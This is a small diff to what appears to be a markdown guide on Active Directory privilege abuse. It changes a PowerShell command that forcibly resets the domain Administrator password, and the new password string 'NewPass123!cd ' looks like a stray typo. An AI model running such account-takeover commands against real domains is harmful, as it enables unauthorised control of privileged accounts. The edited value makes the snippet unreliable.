@@ -68,7 +68,7 @@ Set-DomainUserPassword -Identity Administrator \
 
 ```powershell
 # Try this 
-Set-ADAccountPassword -Identity "Administrator" -NewPassword (ConvertTo-SecureString "NewPass123!" -AsPlainText -Force) -Reset
+Set-ADAccountPassword -Identity "Administrator" -NewPassword (ConvertTo-SecureString "NewPass123!cd " -AsPlainText -Force) -Reset
 ```
 
 ## 8.3 Exchange / Org Admin Abuse
